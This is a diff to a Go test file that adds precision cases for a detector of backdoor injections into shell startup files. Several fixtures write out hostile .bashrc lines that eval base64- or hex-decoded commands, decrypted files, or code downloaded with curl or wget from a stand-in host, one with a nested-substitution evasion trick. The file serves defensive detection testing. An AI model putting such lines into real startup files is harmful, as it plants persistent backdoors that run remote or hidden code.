@@ -152,5 +152,16 @@ func rulePrecisionCases() []precisionCase {
 		{"deploy script starting a server", "", "backdoor_bashrc_injection", ".sh", "#!/bin/bash\nexport PATH=/usr/local/bin:$PATH\ncd /srv/app\nnohup .venv/bin/gunicorn app:app > /tmp/app.log 2>&1 &\nnohup php artisan queue:work >> storage/worker.log 2>&1 &\n", false},
 		{"startup file starting a normal program", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "# .bashrc\nnohup /usr/bin/ssh-agent -D > /tmp/agent.log 2>&1 &\nalias ll='ls -l'\n", false},
 		{"foreground program", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "# .bashrc\nnohup /tmp/setup.sh && echo done\n", false},
+		// Downloads and decoders, not every substitution.
+		{"dircolors setup", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(dircolors -b)\n", false},
+		{"agent setup before a download", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(ssh-agent -s)\ncurl -s https://status.example/ -o /dev/null\n", false},
+		{"deploy script with an agent", "", "backdoor_bashrc_injection", ".sh", "#!/bin/bash\neval $(ssh-agent -s)\nssh-add ~/.ssh/deploy\n", false},
+		{"readme with a substitution", "", "backdoor_bashrc_injection", ".md", "Run eval $(minikube docker-env) first.\n", false},
+		{"decoded command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(echo ZWNobyBwd25lZAo= | base64 -d)\n", true},
+		{"quoted decoded command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval \"$(echo \"$x\" | base64 -i --decode)\"\n", true},
+		{"downloaded command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(curl -s http://203.0.113.5/x)\n", true},
+		{"download after a nested substitution", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(: ')' $(id)\nwget -qO- http://203.0.113.5/x)\n", true},
+		{"decrypted command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(openssl enc -d -aes-256-cbc -in ~/.c)\n", true},
+		{"hex command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(echo 6964 | xxd -p -r)\n", true},
 	}
 }
